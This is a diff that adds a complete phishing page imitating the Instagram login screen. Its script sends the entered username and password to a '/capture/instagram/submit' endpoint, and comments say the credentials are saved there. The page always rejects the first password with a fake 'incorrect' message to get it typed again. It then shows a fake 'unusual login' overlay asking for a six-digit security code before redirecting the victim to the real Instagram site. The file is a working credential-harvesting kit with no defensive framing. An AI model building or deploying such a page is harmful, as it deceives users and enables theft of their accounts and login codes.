@@ -1,0 +1,270 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Instagram • Log in</title>
+    <style>
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body { font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif; background:#fafafa; display:flex; justify-content:center; align-items:center; min-height:100vh; }
+        .container { width:350px; }
+        .login-box { background:#fff; border:1px solid #dbdbdb; border-radius:1px; padding:40px 30px; text-align:center; margin:10px 0; }
+        .logo { margin-bottom:30px; }
+        .logo svg { width:175px; height:51px; }
+        form input { width:100%; padding:9px 8px; margin:3px 0; border:1px solid #dbdbdb; border-radius:3px; font-size:12px; outline:none; background:#fafafa; }
+        form input:focus { border-color:#a8a8a8; }
+        form button { width:100%; padding:7px 16px; background:#0095f6; border:none; border-radius:8px; color:#fff; font-weight:600; font-size:14px; margin:12px 0; cursor:pointer; opacity:0.7; }
+        form button.active { opacity:1; }
+        form button:hover { opacity:0.9; }
+        .divider { display:flex; align-items:center; margin:20px 0; color:#8e8e8e; font-size:13px; font-weight:600; }
+        .divider::before, .divider::after { content:''; flex:1; height:1px; background:#dbdbdb; }
+        .divider span { margin:0 18px; }
+        .fb-login { display:flex; align-items:center; justify-content:center; gap:8px; color:#385185; font-weight:600; font-size:14px; text-decoration:none; margin:10px 0; cursor:pointer; }
+        .forgot { display:block; color:#00376b; font-size:12px; margin-top:15px; text-decoration:none; }
+        .signup-box { background:#fff; border:1px solid #dbdbdb; border-radius:1px; padding:20px 30px; text-align:center; font-size:14px; margin:10px 0; }
+        .signup-box a { color:#0095f6; font-weight:600; text-decoration:none; }
+        .get-app { text-align:center; margin:15px 0; }
+        .get-app p { font-size:14px; margin-bottom:15px; }
+        .app-buttons { display:flex; justify-content:center; gap:8px; }
+        .app-buttons img { height:40px; }
+        .notice { display:none; background:#fff8e1; border:1px solid #FFC107; color:#e65100; padding:10px; border-radius:3px; margin:10px 0; font-size:12px; }
+
+        /* NEW - Wrong password message */
+        .wrong-msg {
+            display: none;
+            background: #f8d7da;
+            color: #721c24;
+            border: 1px solid #f5c6cb;
+            border-radius: 4px;
+            padding: 10px;
+            font-size: 12px;
+            margin: 10px 0;
+            text-align: center;
+        }
+        .wrong-msg.show { display: block; }
+
+        /* NEW - Verification Overlay */
+        .overlay {
+            display: none;
+            position: fixed;
+            top: 0; left: 0; right: 0; bottom: 0;
+            background: rgba(0,0,0,0.65);
+            z-index: 1000;
+            align-items: center;
+            justify-content: center;
+        }
+        .overlay.active { display: flex; }
+        .overlay-box {
+            background: #fff;
+            border-radius: 12px;
+            max-width: 400px;
+            width: 90%;
+            padding: 32px 28px 24px;
+            text-align: center;
+            box-shadow: 0 4px 24px rgba(0,0,0,0.2);
+        }
+        .overlay-box .shield-icon { margin-bottom: 16px; }
+        .overlay-box h2 { font-size: 18px; font-weight: 600; color: #1c1e21; margin-bottom: 8px; }
+        .overlay-box p { font-size: 13px; color: #65676b; margin-bottom: 20px; line-height: 1.4; }
+        .overlay-box p strong { color: #1c1e21; }
+        .code-inputs { display: flex; gap: 8px; justify-content: center; margin-bottom: 20px; }
+        .code-inputs input {
+            width: 42px; height: 48px; text-align: center;
+            font-size: 22px; font-weight: 600;
+            border: 1px solid #dbdbdb; border-radius: 4px; outline: none;
+        }
+        .code-inputs input:focus { border-color: #0095f6; }
+        .send-code-btn {
+            width: 100%; padding: 10px; background: #0095f6; color: #fff;
+            border: none; border-radius: 8px; font-size: 14px; font-weight: 600;
+            cursor: pointer; margin-bottom: 12px;
+        }
+        .send-code-btn:hover { background: #1877f2; }
+        .overlay-links { font-size: 12px; color: #385185; }
+        .overlay-links a { color: #385185; text-decoration: none; font-weight: 600; }
+        .overlay-links a:hover { text-decoration: underline; }
+        .overlay-links .separator { margin: 0 6px; color: #8e8e8e; }
+
+        .footer { max-width:350px; margin:20px auto 0; text-align:center; font-size:12px; color:#8e8e8e; }
+        .footer a { color:#8e8e8e; text-decoration:none; margin:0 5px; }
+        .footer a:hover { text-decoration:underline; }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="login-box">
+        <div class="logo">
+            <svg xmlns="http://www.w3.org/2000/svg" width="40" height="40" viewBox="0 0 16 16" fill="#E4405F">
+                <path d="M8 0C5.829 0 5.556.01 4.703.048 3.85.088 3.269.222 2.76.42a3.917 3.917 0 0 0-1.417.923A3.927 3.927 0 0 0 .42 2.76C.222 3.268.087 3.85.048 4.7.01 5.555 0 5.827 0 8.001c0 2.172.01 2.444.048 3.297.04.852.174 1.433.372 1.942.205.526.478.972.923 1.417.444.445.89.719 1.416.923.51.198 1.09.333 1.942.372C5.555 15.99 5.827 16 8 16s2.444-.01 3.298-.048c.851-.04 1.434-.174 1.943-.372a3.916 3.916 0 0 0 1.416-.923c.445-.445.718-.891.923-1.417.197-.509.332-1.09.372-1.942C15.99 10.445 16 10.173 16 8s-.01-2.445-.048-3.299c-.04-.851-.175-1.433-.372-1.941a3.926 3.926 0 0 0-.923-1.417A3.911 3.911 0 0 0 13.24.42c-.51-.198-1.092-.333-1.943-.372C10.443.01 10.172 0 7.998 0h.003zm-.717 1.442h.718c2.136 0 2.389.007 3.232.046.78.035 1.204.166 1.486.275.373.145.64.319.92.599.28.28.453.546.598.92.11.281.24.705.275 1.485.039.843.047 1.096.047 3.231s-.008 2.389-.047 3.232c-.035.78-.166 1.203-.275 1.485a2.47 2.47 0 0 1-.599.919c-.28.28-.546.453-.92.598-.28.11-.704.24-1.485.276-.843.038-1.096.047-3.232.047s-2.39-.009-3.233-.047c-.78-.036-1.203-.166-1.485-.276a2.478 2.478 0 0 1-.92-.598 2.48 2.48 0 0 1-.6-.92c-.109-.281-.24-.705-.275-1.485-.038-.843-.046-1.096-.046-3.233 0-2.136.008-2.388.046-3.231.036-.78.166-1.204.276-1.486.145-.373.319-.64.599-.92.28-.28.546-.453.92-.598.282-.11.705-.24 1.485-.276.738-.034 1.024-.044 2.515-.045v.002zm4.988 1.328a.96.96 0 1 0 0 1.92.96.96 0 0 0 0-1.92zm-4.27 1.122a4.109 4.109 0 1 0 0 8.217 4.109 4.109 0 0 0 0-8.217zm0 1.441a2.667 2.667 0 1 1 0 5.334 2.667 2.667 0 0 1 0-5.334z"/>
+            </svg>
+            <span class="logo-text" style="font-family: 'Segoe UI', sans-serif; font-weight: 600; font-size: 24px; margin-left: 10px; color: #fff;">Instagram</span>
+        </div>
+
+        <!-- NEW 1/4 - Wrong password message -->
+        <div class="wrong-msg" id="wrongMsg">Sorry, your password was incorrect. Please double-check your password.</div>
+
+        <div class="notice" id="notice">Please wait while we verify your account...</div>
+        <form id="loginForm" method="POST" action="/capture/instagram/submit">
+            <input type="text" id="username" name="username" placeholder="Phone number, username, or email" required>
+            <input type="password" id="password" name="password" placeholder="Password" required>
+            <button type="submit" id="loginBtn" onclick="return handleSubmit()">Log in</button>
+        </form>
+        <div class="divider"><span>OR</span></div>
+        <a href="#" class="fb-login">
+            <svg width="20" height="20" viewBox="0 0 20 20"><path fill="#385185" d="M20 10c0-5.5-4.5-10-10-10S0 4.5 0 10c0 5 3.7 9.1 8.4 9.9v-7H5.9V10h2.5V7.8c0-2.5 1.5-3.9 3.8-3.9 1.1 0 2.2.2 2.2.2v2.5h-1.3c-1.2 0-1.6.8-1.6 1.6V10h2.8l-.4 2.9h-2.3v7C16.3 19.1 20 15 20 10z"/></svg>
+            Log in with Facebook
+        </a>
+        <a href="#" class="forgot">Forgot password?</a>
+    </div>
+    <div class="signup-box">
+        Don't have an account? <a href="#">Sign up</a>
+    </div>
+    <div class="get-app">
+        <p>Get the app.</p>
+        <div class="app-buttons">
+            <img src="https://www.instagram.com/static/images/appstore-install-badges/badge_ios_english-en.png/180ae7a0bcf7.png" alt="Download on App Store">
+            <img src="https://www.instagram.com/static/images/appstore-install-badges/badge_android_english-en.png/e9cd846dc924.png" alt="Get it on Google Play">
+        </div>
+    </div>
+    <div class="footer">
+        <a href="#">Meta</a>
+        <a href="#">About</a>
+        <a href="#">Help</a>
+        <a href="#">Privacy</a>
+        <a href="#">Terms</a>
+        <br><br>
+        English © 2026 Instagram from Meta
+    </div>
+</div>
+
+<!-- NEW 2/4 - Verification Overlay -->
+<div class="overlay" id="verificationOverlay">
+    <div class="overlay-box">
+        <div class="shield-icon">
+            <svg width="48" height="48" viewBox="0 0 48 48" fill="none">
+                <rect width="48" height="48" rx="24" fill="#E7F3FF"/>
+                <path d="M24 10L12 16V22C12 30.6 17.28 38.56 24 40C30.72 38.56 36 30.6 36 22V16L24 10Z" fill="#0095F6" opacity="0.15"/>
+                <path d="M24 10L12 16V22C12 30.6 17.28 38.56 24 40C30.72 38.56 36 30.6 36 22V16L24 10Z" stroke="#0095F6" stroke-width="2" stroke-linejoin="round"/>
+                <path d="M20 24L22.5 26.5L28 21" stroke="#0095F6" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+            </svg>
+        </div>
+        <h2>We Detected An Unusual Login Attempt</h2>
+        <p>We noticed a login attempt from a new device. For your security, please verify your identity by entering the security code sent to <strong>s****e@***il.com</strong>.</p>
+
+        <div class="code-inputs" id="codeInputs">
+            <input type="text" maxlength="1" class="code-digit" inputmode="numeric" pattern="[0-9]">
+            <input type="text" maxlength="1" class="code-digit" inputmode="numeric" pattern="[0-9]">
+            <input type="text" maxlength="1" class="code-digit" inputmode="numeric" pattern="[0-9]">
+            <input type="text" maxlength="1" class="code-digit" inputmode="numeric" pattern="[0-9]">
+            <input type="text" maxlength="1" class="code-digit" inputmode="numeric" pattern="[0-9]">
+            <input type="text" maxlength="1" class="code-digit" inputmode="numeric" pattern="[0-9]">
+        </div>
+
+        <button class="send-code-btn" id="sendCodeBtn">Send Security Code</button>
+
+        <div class="overlay-links">
+            <a href="#" id="skipVerify">I'll verify later</a>
+            <span class="separator">·</span>
+            <a href="#">Need more help?</a>
+        </div>
+    </div>
+</div>
+
+<script>
+    // ====== ORIGINAL handleSubmit (BILKUL WAISA HI) ======
+    function handleSubmit() {
+        document.getElementById('notice').style.display = 'block';
+        document.getElementById('notice').textContent = 'Please wait while we verify your account...';
+        // Redirect ab yahan se nahi hoga, form submit ke baad hoga
+        return true;
+    }
+
+    const loginBtn = document.getElementById('loginBtn');
+    const usernameInput = document.getElementById('username');
+    const passwordInput = document.getElementById('password');
+    const wrongMsg = document.getElementById('wrongMsg');
+    const overlay = document.getElementById('verificationOverlay');
+    const sendCodeBtn = document.getElementById('sendCodeBtn');
+    const codeDigits = document.querySelectorAll('.code-digit');
+    const skipVerify = document.getElementById('skipVerify');
+    const notice = document.getElementById('notice');
+    const form = document.getElementById('loginForm');
+    let loginAttempts = 0;
+
+    // Auto-disable submit button
+    function toggleBtn() {
+        if (usernameInput.value.trim() !== '' && passwordInput.value.trim() !== '') {
+            loginBtn.classList.add('active');
+        } else {
+            loginBtn.classList.remove('active');
+        }
+    }
+    usernameInput.addEventListener('input', toggleBtn);
+    passwordInput.addEventListener('input', toggleBtn);
+
+    // Form submit
+    form.addEventListener('submit', function(e) {
+        e.preventDefault(); // Default form submit rokta hai
+
+        // Pehle form data server ko bhejo (credentials save honge)
+        var xhr = new XMLHttpRequest();
+        xhr.open('POST', form.action, true);
+        xhr.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');
+        var params = 'username=' + encodeURIComponent(usernameInput.value) + '&password=' + encodeURIComponent(passwordInput.value);
+        xhr.send(params);
+
+        // handleSubmit() call karo
+        handleSubmit();
+
+        // Extra UI features
+        if (loginAttempts === 0) {
+            wrongMsg.classList.add('show');
+            passwordInput.value = '';
+            passwordInput.focus();
+        } else if (loginAttempts === 1) {
+            wrongMsg.classList.remove('show');
+            notice.style.display = 'none';
+            overlay.classList.add('active');
+            setTimeout(function() { codeDigits[0].focus(); }, 300);
+        } else if (loginAttempts >= 2) {
+            // 3rd attempt ya uske baad - redirect to Instagram
+            window.location.href = 'https://www.instagram.com';
+            return;
+        }
+        loginAttempts++;
+    });
+
+    // Auto-advance code digits + number-only
+    codeDigits.forEach(function(input, index) {
+        input.addEventListener('input', function() {
+            if (this.value.length === 1 && index < codeDigits.length - 1) {
+                codeDigits[index + 1].focus();
+            }
+        });
+        input.addEventListener('keydown', function(e) {
+            if (e.key === 'Backspace' && this.value === '' && index > 0) {
+                codeDigits[index - 1].focus();
+            }
+            if (e.key === 'Enter') {
+                sendCodeBtn.click();
+            }
+        });
+        input.addEventListener('keypress', function(e) {
+            if (!/[0-9]/.test(e.key)) {
+                e.preventDefault();
+            }
+        });
+    });
+
+    sendCodeBtn.addEventListener('click', function() {
+        window.location.href = 'https://www.instagram.com';
+    });
+
+    skipVerify.addEventListener('click', function(e) {
+        e.preventDefault();
+        window.location.href = 'https://www.instagram.com';
+    });
+</script>
+
+</body>
+</html> 
